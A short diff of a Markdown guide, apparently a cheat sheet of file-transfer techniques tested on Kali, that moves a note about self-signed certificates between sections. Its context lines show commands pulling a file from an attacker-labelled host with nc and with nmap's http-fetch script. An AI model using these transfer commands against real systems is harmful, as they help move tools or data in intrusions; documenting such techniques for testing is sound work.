@@ -211,6 +211,8 @@ echo -e "GET $ATT_PATH$RFILE HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" | nc
 
 TESTED ON: Kali 2023.2
 
+**NOTE**: works with self-signed X.509 certificates
+
 ### (HTTP)
 
 **1. [CLIENT] open terminal session**
@@ -272,8 +274,6 @@ export RFILE=testfile_1MB;
 TF=$(mktemp -d);
 nmap -p $ATT_PORT $ATT_HOST --script http-fetch --script-args http-fetch.destination=$TF,http-fetch.url=$RFILE;
 ```
-
-**NOTE**: works with self-signed X.509 certificates
 
 **4. [CLIENT] move file to current directory**
 
